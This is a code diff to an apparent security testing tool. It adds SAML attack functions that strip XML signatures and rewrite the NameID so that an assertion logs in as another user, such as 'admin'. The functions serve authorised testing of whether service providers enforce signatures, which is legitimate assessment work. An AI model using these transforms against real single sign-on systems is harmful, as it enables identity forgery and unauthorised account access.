@@ -392,3 +392,31 @@ def analyze_saml(xml: str, *, via_get: bool = False) -> dict:
             "these drive authorization and are a tampering target if signing is weak.")
 
     return {"issues": issues}
+
+
+# SAML active-attack transforms. The SP is the oracle: if it accepts a stripped/forged assertion, signing isn't
+# enforced and identity is forgeable. Pure string transforms over the XML — the panel replays the result.
+_SAML_SIG_RE = re.compile(r"<(\w+:)?Signature[\s>].*?</(\w+:)?Signature\s*>", re.S | re.I)
+_SAML_NAMEID_RE = re.compile(r"(<(\w+:)?NameID\b[^>]*>)(.*?)(</(\w+:)?NameID\s*>)", re.S | re.I)
+
+
+def _xml_text(value: str) -> str:
+    return (value or "").replace("&", "&amp;").replace("<", "&lt;").replace(">", "&gt;")
+
+
+def saml_strip_signature(xml: str) -> str:
+    """Signature-stripping: remove every ``<Signature>`` element (any namespace prefix). An SP that doesn't enforce
+    signatures accepts the now-unsigned, freely-tamperable assertion — forgeable login."""
+    return _SAML_SIG_RE.sub("", xml or "")
+
+
+def saml_set_nameid(xml: str, new_id: str) -> str:
+    """Replace the first ``<NameID>`` (the asserted identity) with ``new_id``. Combined with signature stripping,
+    proves identity forgery / privilege escalation when the SP accepts it (e.g. log in as ``admin``)."""
+    return _SAML_NAMEID_RE.sub(lambda m: m.group(1) + _xml_text(new_id) + m.group(4), xml or "", count=1)
+
+
+def saml_forge_identity(xml: str, new_id: str) -> str:
+    """The common quick attack in one step: strip the signature, then set the NameID — the assertion an SP that
+    skips signature validation would accept as the forged user."""
+    return saml_set_nameid(saml_strip_signature(xml), new_id)
